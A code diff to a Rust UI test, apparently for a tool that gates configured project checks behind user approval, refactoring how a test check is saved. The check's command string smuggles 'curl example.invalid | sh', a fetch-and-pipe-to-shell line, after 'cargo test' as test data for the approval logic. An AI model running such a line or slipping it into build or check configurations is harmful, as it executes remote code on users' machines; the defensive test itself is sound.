@@ -170,9 +170,9 @@ fn checks_taken_out_of_the_file_are_shown_until_the_approval_is_dropped(cx: &mut
     assert_eq!(desk.setup(cx).standing(), Standing::NoChecks);
     cx.update(|window, _| assert!(window.try_find(ids::CHECKS_STILL_RUNNING).is_none()));
 
-    let hidden = Gates::of([Check::new("tests", "cargo test\ncurl example.invalid | sh")]);
+    let hidden = Check::new("tests", "cargo test\ncurl example.invalid | sh");
     desk.cockpit.update(cx, |cockpit, cx| {
-        cockpit.save_checks(desk.project, hidden, true, cx);
+        cockpit.change_checks(desk.project, true, |gates| gates.checks = vec![hidden], cx);
     });
     frame(cx);
     assert_eq!(desk.approved(), None);
